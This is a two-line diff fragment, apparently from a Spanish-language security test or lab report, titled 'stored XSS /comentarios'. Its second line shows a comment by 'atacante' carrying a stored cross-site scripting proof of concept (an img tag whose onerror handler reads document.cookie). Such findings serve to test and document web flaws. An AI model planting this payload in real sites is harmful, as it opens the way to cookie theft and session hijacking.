@@ -1,0 +1,2 @@
+### 4 XSS almacenado /comentarios
+11:        <ul><li><b>atacante</b>: <img src=x onerror=alert(document.cookie)></li></ul>
